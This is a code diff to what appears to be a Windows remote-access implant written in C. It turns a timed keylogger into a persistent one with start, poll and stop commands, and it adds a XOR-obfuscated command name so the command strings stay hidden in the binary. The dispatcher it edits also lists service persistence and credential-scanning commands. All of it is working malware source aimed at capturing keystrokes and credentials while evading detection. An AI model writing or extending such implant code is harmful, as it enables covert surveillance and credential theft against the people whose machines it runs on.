@@ -59,7 +59,6 @@ enum {
     FS_PORT_MAX = 65535,
     FS_BEACON_EXTRA = 8,
     FS_SHELLEXEC_MIN_SUCCESS = 32,
-    FS_KEYLOG_SECONDS = 10U,
     FS_XOR_KEY = 0x42,
     FS_PAYLOAD_XOR_KEY = 0x5A
 };
@@ -139,6 +138,9 @@ extern IMAGE_DOS_HEADER __ImageBase;
 /* XOR-encoded commands; they never appear in clear text in the binary. */
 static const unsigned char FS_CMD_KEYLOG[] = {'K' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'Y' ^ FS_XOR_KEY,
                                               'L' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY, 'G' ^ FS_XOR_KEY};
+static const unsigned char FS_CMD_KEYLOGSTOP[] = {
+    'K' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'Y' ^ FS_XOR_KEY, 'L' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY,
+    'G' ^ FS_XOR_KEY, 'S' ^ FS_XOR_KEY, 'T' ^ FS_XOR_KEY, 'O' ^ FS_XOR_KEY, 'P' ^ FS_XOR_KEY};
 static const unsigned char FS_CMD_SVC_PERSIST[] = {
     'S' ^ FS_XOR_KEY, 'V' ^ FS_XOR_KEY, 'C' ^ FS_XOR_KEY, '_' ^ FS_XOR_KEY,
     'P' ^ FS_XOR_KEY, 'E' ^ FS_XOR_KEY, 'R' ^ FS_XOR_KEY, 'S' ^ FS_XOR_KEY,
@@ -438,8 +440,16 @@ static void fs_cmd_svc_unpersist(fs_agent_ctx_s *ctx, char *output, size_t outpu
 
 static void fs_cmd_keylog(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
     (void)ctx;
-    const char *keys = keylog_start(FS_KEYLOG_SECONDS);
-    (void)snprintf(output, output_len, "%s", keys != NULL ? keys : "[keylog failed]");
+    if (keylog_is_active()) {
+        (void)keylog_get(output, output_len);
+    } else {
+        (void)snprintf(output, output_len, "%s", keylog_start());
+    }
+}
+
+static void fs_cmd_keylog_stop(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
+    (void)ctx;
+    (void)keylog_stop(output, output_len);
 }
 
 static void fs_cmd_credscan(fs_agent_ctx_s *ctx, char *output, size_t output_len) {
@@ -480,6 +490,7 @@ static void fs_dispatch_command(fs_agent_ctx_s *ctx, const char *command, char *
                                 size_t output_len) {
     static const fs_command_s commands[] = {
         {FS_CMD_KEYLOG, sizeof(FS_CMD_KEYLOG) - 1U, fs_cmd_keylog},
+        {FS_CMD_KEYLOGSTOP, sizeof(FS_CMD_KEYLOGSTOP) - 1U, fs_cmd_keylog_stop},
         {FS_CMD_SVC_PERSIST, sizeof(FS_CMD_SVC_PERSIST) - 1U, fs_cmd_svc_persist},
         {FS_CMD_SVC_UNPERSIST, sizeof(FS_CMD_SVC_UNPERSIST) - 1U, fs_cmd_svc_unpersist},
         {FS_CMD_CREDSCAN, sizeof(FS_CMD_CREDSCAN) - 1U, fs_cmd_credscan},
